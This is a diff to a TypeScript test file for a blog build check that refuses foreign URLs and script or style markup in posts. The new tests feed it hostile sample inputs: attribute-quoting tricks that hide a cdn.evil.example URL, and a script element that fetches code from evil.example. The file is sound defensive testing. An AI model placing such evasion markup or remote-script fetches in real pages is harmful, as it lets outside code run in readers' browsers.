@@ -1,7 +1,7 @@
 /** The cases ADR-0255 promises, run by `npm run build` before the site is built. */
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { foreignOrigins } from './post-origins.ts';
+import { foreignOrigins, originProblems } from './post-origins.ts';
 
 const ALLOWED = [/rahdar\.dev/, /github\.com\/sudoitir/];
 const refused = (md: string) => foreignOrigins(md, ALLOWED);
@@ -57,4 +57,21 @@ test('an autolink and a bare URL fail', () => {
 
 test('an allowed origin passes in an image and in HTML', () => {
   assert.deepEqual(refused('![ok](https://rahdar.dev/x.webp) <img src="https://rahdar.dev/y.webp">'), []);
+});
+
+test('a > inside a quoted attribute does not hide the URL behind inline-code backticks', () => {
+  const evil = 'https://cdn.evil.example/p.png';
+  assert.deepEqual(refused('<svg><image title="`>" href="' + evil + '" x="`"/></svg>'), [evil]);
+  assert.deepEqual(refused('<img title="`>" src="' + evil + '" x="`">'), [evil]);
+  assert.notDeepEqual(originProblems('<div title="`>" style="background-image:url(' + evil + ')" x="`"></div>', ALLOWED), []);
+});
+
+test('a script element, a style element and a style attribute are refused', () => {
+  const problems = (md: string) => originProblems(md, ALLOWED);
+  assert.deepEqual(problems('<script setup>\nfetch(`https://evil.example/x.js`)\n</script>'), [
+    '<script> element is not allowed in a post',
+  ]);
+  assert.deepEqual(problems('<style>p{color:red}</style>'), ['<style> element is not allowed in a post']);
+  assert.deepEqual(problems('<p style="color:red">x</p>'), ['style attribute is not allowed in a post']);
+  assert.deepEqual(problems('<p title="style=x">fine</p> and [a](https://example.org/)'), []);
 });
